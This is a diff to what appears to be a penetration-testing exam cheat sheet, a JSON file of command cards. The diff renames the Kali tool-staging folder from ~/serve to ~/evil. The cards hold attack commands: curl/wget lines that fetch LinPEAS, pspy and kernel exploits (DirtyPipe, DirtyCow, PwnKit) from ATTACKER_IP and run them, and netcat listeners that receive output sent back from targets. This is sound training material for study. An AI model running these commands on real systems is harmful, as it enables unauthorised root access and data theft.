@@ -12118,8 +12118,8 @@
     "explanation": "Run this first. It answers the four questions that solve most Linux boxes - sudo rules, SUID binaries, capabilities, cron, loopback listeners, real shell users - in about five seconds, before any script has finished"
    },
    {
-    "cmd": "mkdir -p ~/serve && cp /usr/share/peass/linpeas/linpeas.sh ~/serve/ && cd ~/serve && sudo python3 -m http.server 80",
-    "explanation": "[KALI] Copy linpeas.sh into ~/serve, the same folder that holds pspy and your other tools, and serve it. Port 80 needs sudo",
+    "cmd": "cd ~/evil && sudo python3 -m http.server 80",
+    "explanation": "[KALI] ~/evil already holds linpeas.sh, winpeas.exe, nc.exe, mimikatz and the rest. Serve it; port 80 needs sudo",
     "note": "Port 80 needs root on Kali, or pick a high port and change the URL in the download command to match."
    },
    {
@@ -12127,8 +12127,8 @@
     "explanation": "Fetch LinPEAS to /tmp, run it, and keep the output in a file. The saved copy is the point: LinPEAS prints far more than fits in a scrollback buffer"
    },
    {
-    "cmd": "mkdir -p ~/evil && nc -lvnp 9001 > ~/evil/linpeas-output.txt",
-    "explanation": "[KALI] Before the transfer: listen for the capture and write it where peasread reads it. Leave it running, then send from the target with the next step"
+    "cmd": "nc -lvnp 9001 > linpeas-output.txt",
+    "explanation": "[KALI, in ~/evil] Before the transfer: listen for the capture. Leave it running, then send from the target with the next step"
    }
   ],
   "links": [
@@ -12210,8 +12210,8 @@
     "explanation": "On the target, after the run: send the saved output back. Kali listens first with the next command; then ls -lh the file on Kali to check the size before you read it"
    },
    {
-    "cmd": "cd ~/evil && peasread linpeas-output.txt && xdg-open linpeas-output.html",
-    "explanation": "[KALI] Read it with your parser: CHECK THESE FIRST lists the usual ways up with the next command, kernel CVEs last. It writes the clean text, JSON and an offline HTML report beside the capture; peasread replaces peas2json.py and json2html.py"
+    "cmd": "peasread linpeas-output.txt && xdg-open linpeas-output.html",
+    "explanation": "[KALI, in ~/evil] CHECK THESE FIRST lists the usual ways up with the next command, kernel CVEs last. Writes the clean text, JSON and HTML report beside the capture"
    },
    {
     "cmd": "curl -s http://ATTACKER_IP/linpeas.sh | sh | tee /tmp/linpeas-output.txt",
@@ -12219,11 +12219,11 @@
    },
    {
     "cmd": "wget http://ATTACKER_IP/markpeas.py -O /tmp/mp.py && python3 /tmp/mp.py --auto --exam",
-    "explanation": "Your own privesc enumeration beside linPEAS: confidence tiers and the GTFOBins payload per hit. Staged in ~/serve already"
+    "explanation": "Your own privesc enumeration beside linPEAS: confidence tiers and the GTFOBins payload per hit. Staged in ~/evil already"
    },
    {
     "cmd": "unix-privesc-check standard | grep -i warning",
-    "explanation": "A second opinion with different checks from linpeas, warnings only. Copy /usr/bin/unix-privesc-check from Kali into ~/serve to transfer it"
+    "explanation": "A second opinion with different checks from linpeas, warnings only. Copy /usr/bin/unix-privesc-check from Kali into ~/evil to transfer it"
    }
   ],
   "seeAlso": [
@@ -12247,8 +12247,8 @@
   "objective": "Turn a linPEAS dump into at most three leads, each on the card that exploits it, without reading the whole file.",
   "commands": [
    {
-    "cmd": "cd ~/evil && peasread linpeas-output.txt",
-    "explanation": "[KALI] Read it with peasread 2.0 first: CHECK THESE FIRST lists readable keys, dropped files, users who can reach root, sudo and SUID hits, each with the next command; kernel CVEs come last as the last resort. The greps below are the on-target fallback when the file never made it back"
+    "cmd": "peasread linpeas-output.txt",
+    "explanation": "[KALI, in ~/evil] Read it with peasread 2.0 first: CHECK THESE FIRST lists readable keys, dropped files, users who can reach root, sudo and SUID hits, each with the next command; kernel CVEs come last as the last resort. The greps below are the on-target fallback when the file never made it back"
    },
    {
     "cmd": "grep -nE '95%|99%' /tmp/linpeas-output.txt | head -40",
@@ -12265,7 +12265,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "cd ~/evil && peasread linpeas-output.txt --top 50 && xdg-open linpeas-output.html",
+    "cmd": "peasread linpeas-output.txt --top 50 && xdg-open linpeas-output.html",
     "explanation": "[KALI] The same read plus the fifty strongest red lines, and the offline HTML report in the browser"
    },
    {
@@ -13256,11 +13256,11 @@
   "description": "pspy watches ALL processes running on the system without root. Catches hidden cron jobs, scripts run by other users, and scheduled tasks that don't appear in crontab.",
   "commands": [
    {
-    "cmd": "mkdir -p ~/serve && cd ~/serve && wget -q https://github.com/DominicBreuker/pspy/releases/latest/download/pspy64 && wget -q https://github.com/DominicBreuker/pspy/releases/latest/download/pspy32 && ls -la",
-    "explanation": "[KALI, once] pspy is not part of Kali, so the transfer 404s until you fetch it. This puts pspy64 and pspy32 in ~/serve, the folder you serve tools from. Do it before the exam"
+    "cmd": "cd ~/evil && wget -q https://github.com/DominicBreuker/pspy/releases/latest/download/pspy64 && wget -q https://github.com/DominicBreuker/pspy/releases/latest/download/pspy32 && ls -la pspy*",
+    "explanation": "[KALI, once] pspy is not part of Kali, so the transfer 404s until you fetch it. This puts pspy64 and pspy32 in ~/evil, the folder you serve tools from. Do it before the exam"
    },
    {
-    "cmd": "cd ~/serve && sudo python3 -m http.server 80",
+    "cmd": "cd ~/evil && sudo python3 -m http.server 80",
     "explanation": "[KALI] Serve the folder. Leave it running; the request log shows a 200 or a 404 for every fetch, which is how you tell a missing file from a blocked connection"
    },
    {
@@ -13338,7 +13338,7 @@
     "explanation": "No transfer possible at all: a process-diff loop that prints each new command line as it appears. It misses jobs shorter than a second, which pspy would catch"
    }
   ],
-  "install": "pspy is not part of Kali. Run the first command once on Kali to put pspy64 and pspy32 in ~/serve, the folder you serve tools from."
+  "install": "pspy is not part of Kali. Run the first command once on Kali to put pspy64 and pspy32 in ~/evil, the folder you serve tools from."
  },
  {
   "id": "v3-sa-36c",
@@ -13910,8 +13910,8 @@
   ],
   "alternatives": [
    {
-    "cmd": "searchsploit -m 50808 && gcc 50808.c -o ~/serve/dirtypipe",
-    "explanation": "[KALI] DirtyPipe, CVE-2022-0847, kernels 5.8 up to the 5.16.11, 5.15.25 and 5.10.102 fixes. Copied from the local Exploit-DB and compiled into ~/serve. Compile on the target instead if its glibc is older"
+    "cmd": "searchsploit -m 50808 && gcc 50808.c -o ~/evil/dirtypipe",
+    "explanation": "[KALI] DirtyPipe, CVE-2022-0847, kernels 5.8 up to the 5.16.11, 5.15.25 and 5.10.102 fixes. Copied from the local Exploit-DB and compiled into ~/evil. Compile on the target instead if its glibc is older"
    },
    {
     "cmd": "wget http://ATTACKER_IP/dirtypipe -O /tmp/dp && chmod +x /tmp/dp && /tmp/dp /usr/bin/sudo",
@@ -13926,7 +13926,7 @@
     "explanation": "[KALI] DirtyCow, CVE-2016-5195, kernels 2.6.22 to the 4.8.3 fix, /etc/passwd method. Compile on the target where you can; it adds a root user named firefart"
    }
   ],
-  "install": "PwnKit is not in the local Exploit-DB: download the release binary from https://github.com/ly4k/PwnKit into ~/serve before the exam. DirtyPipe (50808) and DirtyCow (40839) come from searchsploit -m."
+  "install": "PwnKit is not in the local Exploit-DB: download the release binary from https://github.com/ly4k/PwnKit into ~/evil before the exam. DirtyPipe (50808) and DirtyCow (40839) come from searchsploit -m."
  },
  {
   "id": "v3-lpe-5",
@@ -22311,7 +22311,7 @@
   "alternatives": [
    {
     "cmd": "markserve serve --port 80 --upload",
-    "explanation": "Your own transfer hub: serves ~/serve, takes uploads, logs each transfer. markserve cheatsheet prints the fetch one-liner per OS with your IP in it"
+    "explanation": "Your own transfer hub: serves ~/evil, takes uploads, logs each transfer. markserve cheatsheet prints the fetch one-liner per OS with your IP in it"
    },
    {
     "cmd": "curl http://ATTACKER_IP/tool -o /tmp/tool && chmod +x /tmp/tool",
@@ -25944,7 +25944,7 @@
   "kind": "reference",
   "description": "Your own toolkit from the Markroast repo: every tool enumerates, ranks and prints the exact next command, none exploits. markscan stages nmap and hands off; markserve is the transfer hub with a transfer log; marktunnel prints paired pivot commands and proves the tunnel forwards; markpeas is Linux privesc with confidence tiers; markroast, markkatz and markad are PowerShell wizards on top of the real Rubeus and mimikatz; markreport tracks flags, screenshots and the report.",
   "objective": "Know which of the eight does what, and the one invocation each, so the kit is used on the day rather than remembered afterwards.",
-  "install": "On this Kali as ~/.local/bin/markscan, markserve, marktunnel, markpeas, markreport (from ~/Markroast, stdlib only). The target-side files are staged in ~/serve: markpeas.py, markroast.ps1, markkatz.ps1 and markad-standalone.ps1 (one file, Rubeus and mimikatz supplied by you under C:\\Tools). markpeas-win.ps1 is referenced by the README but is not in the repo. Cloned 2026-12-04.",
+  "install": "On this Kali as ~/.local/bin/markscan, markserve, marktunnel, markpeas, markreport (from ~/Markroast, stdlib only). The target-side files are staged in ~/evil: markpeas.py, markroast.ps1, markkatz.ps1 and markad-standalone.ps1 (one file, Rubeus and mimikatz supplied by you under C:\\Tools). markpeas-win.ps1 is referenced by the README but is not in the repo. Cloned 2026-12-04.",
   "commands": [
    {
     "cmd": "markscan scan -t $IP --exam && markscan suggest -t $IP",
@@ -25952,7 +25952,7 @@
    },
    {
     "cmd": "markserve serve --port 80 --upload",
-    "explanation": "The transfer hub: serves ~/serve (needs sudo for 80), accepts uploads so loot comes back, logs every transfer with the time. markserve cheatsheet --os windows --file winPEASx64.exe prints the download one-liner with your IP filled in"
+    "explanation": "The transfer hub: serves ~/evil (needs sudo for 80), accepts uploads so loot comes back, logs every transfer with the time. markserve cheatsheet --os windows --file winPEASx64.exe prints the download one-liner with your IP filled in"
    },
    {
     "cmd": "marktunnel plan --pivot $IP --subnet $SUBNET && marktunnel verify --port 1080 --sweep $SUBNET",
